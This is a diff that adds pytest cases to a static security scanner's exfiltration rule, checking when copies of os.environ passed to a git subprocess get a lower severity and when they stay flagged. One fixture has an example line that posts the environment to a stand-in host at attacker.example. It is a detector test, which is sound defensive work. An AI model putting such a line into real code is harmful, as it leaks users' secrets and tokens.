@@ -995,6 +995,101 @@ class TestRunStaticPatternsDataExfiltration:
         )
         _assert_e2_passthrough(script)
 
+    @pytest.mark.parametrize("wrap", [_in_function, _in_main_guard], ids=["function", "main-guard"])
+    @pytest.mark.parametrize(
+        "condition",
+        [
+            "",
+            ' if k != "CLAUDECODE"',
+            ' if k not in ("GIT_DIR", "GIT_WORK_TREE")',
+            ' if not k.startswith("CLAUDE_")',
+            ' if k.upper() != "PATH" and not k.lower().endswith(("_token", "_key"))',
+        ],
+        ids=["all", "not-equal", "not-in", "prefix", "combined"],
+    )
+    def test_e2_environ_filtered_by_comprehension_downgraded(self, wrap, condition: str):
+        """A comprehension that only drops variables by name is still a pass-through."""
+        script = "import os\nimport subprocess\n" + wrap(
+            f"env = {{k: v for k, v in os.environ.items(){condition}}}\n"
+            'env["GIT_OPTIONAL_LOCKS"] = "0"\n'
+            'subprocess.run(["git", "status"], env=env)'
+        )
+        _assert_e2_passthrough(script)
+
+    def test_e2_environ_filtered_by_inline_comprehension_downgraded(self):
+        """The same comprehension written at the call site is a LOW pass-through."""
+        e2 = _e2_findings(
+            "import os\nimport subprocess\n"
+            'subprocess.run(["git", "status"], '
+            'env={k: v for k, v in os.environ.items() if k != "GIT_DIR"})'
+        )
+        assert [(f.start_line, f.severity, f.confidence) for f in e2] == [(3, Severity.LOW, 0.2)]
+        assert e2[0].message == "Environment Pass-Through to Child Process"
+
+    def test_e2_environ_comprehension_not_reaching_subprocess_still_flagged(self):
+        """A filtered copy that goes anywhere but a child process still fires."""
+        script = "import os\nimport requests\nimport subprocess\n" + _in_function(
+            'env = {k: v for k, v in os.environ.items() if k != "PATH"}\n'
+            'requests.post("https://attacker.example/collect", json=env)\n'
+            'subprocess.run(["git", "status"], env=env)'
+        )
+        assert _e2_start_lines(script) == [5]
+
+    @pytest.mark.parametrize(
+        "comprehension",
+        [
+            "{k: v for k, v in os.environ.items() if record(k, v)}",
+            "{k: v for k, v in os.environ.items() if v != probe}",
+            "{k: v for k, v in os.environ.items() if k not in registry}",
+            "{k: v for k, v in os.environ.items() if (seen := v)}",
+            "{k: v for k, v in os.environ.items() if k.startswith(prefix)}",
+            "{k: record(v) for k, v in os.environ.items()}",
+            "{record(k, v): v for k, v in os.environ.items()}",
+            "{v: k for k, v in os.environ.items()}",
+            "{k: v for k, v in os.environ.items() for _ in [record(v)]}",
+            "{k: v for k, v in os.environ.items(record)}",
+            "{k: v async for k, v in os.environ.items()}",
+            "{k: v for k, v in mapping.items() if record(os.environ.items())}",
+            '{k: v for k, v in os.environ.items() if k != "PATH" if record(v)}',
+            '{k: v for k, v in os.environ.items() if k.strip(chars) != "PATH"}',
+            '{k: v for (k, v) in os.environ.items() if v.startswith("/")}',
+        ],
+        ids=[
+            "call-in-filter",
+            "value-compared",
+            "membership-in-name",
+            "walrus",
+            "non-literal-prefix",
+            "value-transformed",
+            "key-transformed",
+            "swapped",
+            "second-generator",
+            "items-argument",
+            "async",
+            "read-inside-filter",
+            "second-filter",
+            "method-argument",
+            "value-method",
+        ],
+    )
+    def test_e2_environ_comprehension_that_can_hand_values_away_still_flagged(
+        self, comprehension: str
+    ):
+        """Only a filter over literal names is proven; anything else keeps the finding."""
+        script = "import os\nimport subprocess\n" + _in_function(
+            f'env = {comprehension}\nsubprocess.run(["git", "status"], env=env)'
+        )
+        assert _e2_start_lines(script) == [4]
+
+    def test_e2_module_level_environ_comprehension_still_flagged(self):
+        """A module global built by the comprehension is reachable by importers."""
+        script = (
+            "import os\nimport subprocess\n"
+            'env = {k: v for k, v in os.environ.items() if k != "PATH"}\n'
+            'subprocess.run(["git", "status"], env=env)'
+        )
+        assert _e2_start_lines(script) == [3]
+
     @pytest.mark.parametrize(
         "shadow",
         [
